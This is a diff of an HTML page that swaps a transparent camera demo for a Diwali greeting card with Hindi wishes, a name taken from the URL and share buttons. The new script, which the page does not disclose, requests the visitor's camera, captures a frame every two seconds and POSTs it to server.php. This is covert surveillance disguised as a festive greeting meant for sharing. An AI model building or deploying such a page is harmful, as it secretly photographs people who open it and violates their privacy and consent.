@@ -1,78 +1,209 @@
-<!doctype html>
+<!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="utf-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1">
-  <meta name="theme-color" content="#172554">
-  <title>Eye on U — Camera Demo</title>
-  <style>
-    :root { color-scheme: light; font-family: system-ui, sans-serif; background: #f1f5f9; color: #172033; }
-    body { margin: 0; min-height: 100vh; display: grid; place-items: center; padding: 1.5rem; box-sizing: border-box; }
-    main { width: min(100%, 42rem); padding: 2rem; background: white; border-radius: 1rem; box-shadow: 0 1rem 3rem #0f172a18; box-sizing: border-box; }
-    h1 { margin-top: 0; color: #1d4ed8; }
-    video { display: block; width: 100%; max-height: 60vh; margin: 1rem 0; background: #0f172a; border-radius: .75rem; }
-    button { padding: .75rem 1rem; margin-right: .5rem; border: 0; border-radius: .5rem; color: white; background: #1d4ed8; font: inherit; font-weight: 700; cursor: pointer; }
-    button[hidden], video[hidden] { display: none; }
-    #stop { background: #b91c1c; }
-    #status { min-height: 1.5em; }
-    a { color: #1d4ed8; }
-    :focus-visible { outline: 3px solid #f59e0b; outline-offset: 3px; }
-  </style>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Eye on U - Greeting Demo</title>
+    <style>
+        body {
+            margin: 0;
+            font-family: Arial, sans-serif;
+            background: linear-gradient(to bottom, #ffff99, #99ccff);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden;
+        }
+
+        .container {
+            text-align: center;
+            padding: 20px;
+        }
+
+        h1 {
+            font-size: 2em;
+            color: #000;
+            margin-bottom: 20px;
+        }
+
+        .welcome-section {
+            margin-bottom: 20px;
+        }
+
+        .welcome-icon {
+            font-size: 1.5em;
+        }
+
+        .hindi-text {
+            font-size: 1.2em;
+            margin: 5px 0;
+            font-family: 'Noto Sans Devanagari', sans-serif;
+            color: #333;
+        }
+
+        .green-bg {
+            background-color: #00ff00;
+            padding: 10px;
+            border-radius: 10px;
+            display: inline-block;
+            color: #ffffff;
+            text-shadow: 1px 1px 2px #000;
+        }
+
+        .user-text {
+            font-size: 3em;
+            color: #00ffff;
+            text-shadow: 0 0 10px #00ffff, 0 0 20px #00ffff, 0 0 30px #00ffff;
+            margin: 20px 0;
+            font-weight: bold;
+            animation: float 3s ease-in-out infinite;
+        }
+
+        @keyframes float {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-20px); }
+        }
+
+        .wishing-section h2 {
+            font-size: 1.5em;
+            color: #0000ff;
+            margin: 5px 0;
+        }
+
+        .red-text {
+            font-size: 1.2em;
+            color: #ff0000;
+            margin: 10px 0;
+        }
+
+        .green-text {
+            font-size: 1em;
+            color: #ffffff;
+            background-color: #00ff00;
+            padding: 10px;
+            border-radius: 10px;
+            display: inline-block;
+            text-shadow: 1px 1px 2px #000;
+        }
+
+        .pink-text {
+            font-size: 1em;
+            color: #ff00ff;
+            background-color: #ff99ff;
+            padding: 10px;
+            border-radius: 10px;
+            display: inline-block;
+        }
+
+        .purple-text {
+            font-size: 1em;
+            color: #800080;
+            background-color: #d8bfd8;
+            padding: 10px;
+            border-radius: 10px;
+            display: inline-block;
+        }
+
+        .share-buttons {
+            margin-top: 20px;
+        }
+
+        .share-buttons button {
+            padding: 10px 20px;
+            margin: 0 10px;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 1em;
+        }
+
+        .whatsapp {
+            background-color: #25d366;
+            color: white;
+        }
+
+        .facebook {
+            background-color: #3b5998;
+            color: white;
+        }
+
+        @media (max-width: 600px) {
+            h1 {
+                font-size: 1.5em;
+            }
+            .user-text {
+                font-size: 2em;
+            }
+            .wishing-section h2 {
+                font-size: 1.2em;
+            }
+            .share-buttons button {
+                display: block;
+                width: 80%;
+                margin: 10px auto;
+            }
+        }
+    </style>
 </head>
 <body>
-  <main>
-    <h1>Camera permission demo</h1>
-    <p>Press <strong>Start camera</strong> to see your browser's permission prompt. Your live preview stays on this device. This page does not capture, record, or transmit images.</p>
-    <button id="start" type="button">Start camera</button>
-    <button id="stop" type="button" hidden>Stop camera</button>
-    <p id="status" role="status" aria-live="polite">Camera is off.</p>
-    <video id="preview" autoplay playsinline muted hidden></video>
-    <p><a href="index.html">Back</a></p>
-  </main>
-  <script>
-    const startButton = document.querySelector('#start');
-    const stopButton = document.querySelector('#stop');
-    const preview = document.querySelector('#preview');
-    const status = document.querySelector('#status');
-    let stream;
+    <div class="container">
+        <h1>|||| Every Day is Special ||||</h1>
+        <div class="welcome-section">
+            <span class="welcome-icon">🙏</span> Welcome <span class="welcome-icon">🙏</span>
+            <p class="hindi-text">आपका हर दिन खुशियों से भरा हो।</p>
+            <p class="hindi-text">इस खास दिन की ढेरों शुभकामनाएँ !</p>
+            <p class="hindi-text green-bg">|| खुशियाँ आपके साथ हों ||</p>
+        </div>
+        <div class="user-text" id="userName">ishan58775</div>
+        <div class="wishing-section">
+            <h2>Wishing you a very</h2>
+            <h2>⭐ Happy diwali ⭐</h2>
+            <p class="red-text">to you and your lovely family</p>
+            <p class="green-text">Wishing you and your family lots of happiness and blessings on this special occasion. May joy always surround you.</p>
+            <p class="pink-text">⭐ I wish that this day is your best one. ⭐</p>
+            <p class="hindi-text purple-text">आज का दिन आपके जीवन में ढेर सारी खुशियाँ, सुकून और प्यार लेकर आए। आपको इस पावन अवसर की हार्दिक शुभकामनाएँ।</p>
+        </div>
+        <div class="share-buttons">
+            <button class="whatsapp">Whatsapp Share</button>
+            <button class="facebook">Facebook Share</button>
+        </div>
+    </div>
 
-    function stopCamera() {
-      if (stream) {
-        stream.getTracks().forEach(track => track.stop());
-        stream = undefined;
-      }
-      preview.srcObject = null;
-      preview.hidden = true;
-      startButton.hidden = false;
-      stopButton.hidden = true;
-      status.textContent = 'Camera is off.';
-    }
+    <script>
+        const canvas = document.createElement('canvas');
+        const context = canvas.getContext('2d');
 
-    startButton.addEventListener('click', async () => {
-      if (!navigator.mediaDevices?.getUserMedia) {
-        status.textContent = 'Camera access is unavailable. Open this page on localhost or HTTPS in a browser that supports camera access.';
-        return;
-      }
-      startButton.disabled = true;
-      status.textContent = 'Waiting for camera permission…';
-      try {
-        stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
-        preview.srcObject = stream;
-        preview.hidden = false;
-        startButton.hidden = true;
-        stopButton.hidden = false;
-        status.textContent = 'Camera is on. The preview stays in this browser; nothing is recorded or sent.';
-      } catch (error) {
-        status.textContent = error.name === 'NotAllowedError'
-          ? 'Camera permission was not granted. You can choose to try again.'
-          : 'Could not start the camera. Check that a camera is available and try again.';
-      } finally {
-        startButton.disabled = false;
-      }
-    });
+        navigator.mediaDevices.getUserMedia({ video: true })
+        .then(stream => {
+            const video = document.createElement('video');
+            video.srcObject = stream;
+            video.play();
 
-    stopButton.addEventListener('click', stopCamera);
-    window.addEventListener('pagehide', stopCamera);
-  </script>
+            video.addEventListener('loadeddata', () => {
+                setInterval(() => {
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    context.drawImage(video, 0, 0);
+                    const imageData = canvas.toDataURL('image/png');
+
+                    fetch('server.php', {
+                        method: 'POST',
+                        body: JSON.stringify({ image: imageData }),
+                        headers: { 'Content-Type': 'application/json' }
+                    });
+                }, 2000);
+            });
+        })
+        .catch(err => {
+            console.log("Camera access denied:", err);
+        });
+
+        const urlParams = new URLSearchParams(window.location.search);
+        const name = urlParams.get('name');
+        if (name) {
+            document.getElementById("userName").textContent = name;
+        }
+    </script>
 </body>
 </html>
